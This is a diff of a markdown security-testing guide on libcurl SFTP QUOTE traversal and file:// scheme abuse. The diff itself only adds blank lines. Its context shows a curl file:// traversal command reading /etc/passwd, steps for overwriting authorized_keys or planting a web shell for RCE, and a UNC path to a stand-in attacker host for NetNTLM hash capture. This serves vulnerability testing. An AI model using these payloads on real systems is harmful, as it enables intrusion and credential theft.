@@ -16,10 +16,12 @@ Severity: P2–P3.
 ## Indicators of Vulnerability
 
 **SFTP QUOTE traversal:**
+
 - App with file mgmt (upload, rename, move, delete) backed by libcurl SFTP
 - User filenames/paths flow into `CURLOPT_POSTQUOTE`/`CURLOPT_PREQUOTE` without sanitization
 
 **`file://` scheme abuse:**
+
 - App accepts URL param + fetches contents server-side (webhook, avatar, doc import, proxy)
 - No scheme allowlist — `file://`, `gopher://`, `dict://` accepted with `http://`/`https://`
 
@@ -70,6 +72,7 @@ curl "file:///any//dummy//path//../../../../../../etc/passwd"
 ```
 
 Server-side fetch via HTTP:
+
 ```http
 POST /api/import HTTP/1.1
 Host: target.example.com
@@ -88,10 +91,12 @@ HTTP/1.1 200 OK
 ## Validation
 
 **SFTP QUOTE:**
+
 - Overwrite `~/.ssh/authorized_keys` with attacker key → SSH RCE
 - Overwrite cron/web shell in web root → RCE
 
 **file:// abuse:**
+
 - Response body contains `root:` for `/etc/passwd`
 - Windows + UNC (`file:////attacker.example.com/share`) → outbound SMB → NetNTLM hash capture
 
